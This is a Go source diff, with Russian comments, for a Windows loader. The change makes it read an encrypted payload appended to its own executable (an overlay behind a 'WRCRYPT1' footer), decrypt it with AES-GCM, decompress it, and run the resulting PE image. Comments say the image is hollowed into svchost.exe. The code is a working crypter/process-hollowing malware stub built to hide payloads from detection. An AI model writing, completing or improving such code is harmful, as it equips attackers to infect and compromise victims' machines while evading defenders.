@@ -8,7 +8,7 @@ import (
 	"crypto/aes"
 	"crypto/cipher"
 	"crypto/rand"
-	"encoding/base64"
+	"encoding/binary"
 	"encoding/hex"
 	"fmt"
 	"io"
@@ -27,6 +27,11 @@ var rid = ""
 
 // host — в какой системный процесс хеллоуим, выбирается на сборке
 var host = "svchost.exe"
+
+const (
+	footerLen = 69
+	footerMag = "WRCRYPT1"
+)
 
 var (
 	k32 = syscall.NewLazyDLL("kernel32.dll")
@@ -123,31 +128,79 @@ func randName(n int) string {
 	return hex.EncodeToString(b)
 }
 
-func decrypt() ([]byte, error) {
-	key, err := base64.StdEncoding.DecodeString(blobKeyB64)
-	if err != nil {
-		return nil, err
+func selfPath() string {
+	if p, err := os.Executable(); err == nil && p != "" {
+		return p
 	}
-	nonce, err := base64.StdEncoding.DecodeString(blobNonceB64)
-	if err != nil {
-		return nil, err
+	if len(os.Args) > 0 {
+		if p, err := filepath.Abs(os.Args[0]); err == nil {
+			return p
+		}
 	}
-	ct, err := base64.StdEncoding.DecodeString(blobB64)
-	if err != nil {
-		return nil, err
+	return ""
+}
+
+// loadSelf — читает свой файл, забирает оверлей и снимает конверт.
+// вызывать строго до hollowing, пока процесс ещё сам файл.
+// режимы: 0 — только сжатие, 1 — сжатие + aes-gcm, 2 — без упаковки
+func loadSelf() ([]byte, byte, error) {
+	p := selfPath()
+	if p == "" {
+		return nil, 0, fmt.Errorf("нет своего пути")
 	}
-	block, err := aes.NewCipher(key)
+	f, err := os.Open(p)
 	if err != nil {
-		return nil, err
+		return nil, 0, err
+	}
+	defer f.Close()
+	st, err := f.Stat()
+	if err != nil {
+		return nil, 0, err
+	}
+	size := st.Size()
+	if size < footerLen+64 {
+		return nil, 0, fmt.Errorf("мал файл")
+	}
+
+	ft := make([]byte, footerLen)
+	if _, err := f.ReadAt(ft, size-footerLen); err != nil {
+		return nil, 0, err
+	}
+	if string(ft[0:8]) != footerMag {
+		return nil, 0, fmt.Errorf("нет футера")
+	}
+
+	off := int64(binary.LittleEndian.Uint64(ft[8:16]))
+	n := int64(binary.LittleEndian.Uint64(ft[16:24]))
+	mode := ft[68]
+	if off <= 0 || n <= 0 || off+n > size {
+		return nil, 0, fmt.Errorf("битый футер")
+	}
+
+	ct := make([]byte, n)
+	if _, err := f.ReadAt(ct, off); err != nil {
+		return nil, 0, err
+	}
+
+	if mode != 1 {
+		return ct, mode, nil
+	}
+
+	block, err := aes.NewCipher(ft[24:56])
+	if err != nil {
+		return nil, 0, err
 	}
 	gcm, err := cipher.NewGCM(block)
 	if err != nil {
-		return nil, err
+		return nil, 0, err
 	}
-	return gcm.Open(nil, nonce, ct, nil)
+	pt, err := gcm.Open(nil, ft[56:68], ct, nil)
+	if err != nil {
+		return nil, 0, err
+	}
+	return pt, mode, nil
 }
 
-// в конверте лежит deflate-поток, разжимаем перед разбором PE
 func unpack(b []byte) ([]byte, error) {
 	r := flate.NewReader(bytes.NewReader(b))
 	defer r.Close()
@@ -552,15 +605,18 @@ func runFile(img []byte) error {
 }
 
 func main() {
-	img, err := decrypt()
+	raw, mode, err := loadSelf()
 	if err != nil {
-		dbg("расшифровка: " + err.Error())
+		dbg("оверлей: " + err.Error())
 		return
 	}
-	img, err = unpack(img)
-	if err != nil {
-		dbg("распаковка: " + err.Error())
-		return
+	img := raw
+	if mode != 2 {
+		img, err = unpack(raw)
+		if err != nil {
+			dbg("распаковка: " + err.Error())
+			return
+		}
 	}
 	if joined == "1" {
 		runFile(img)
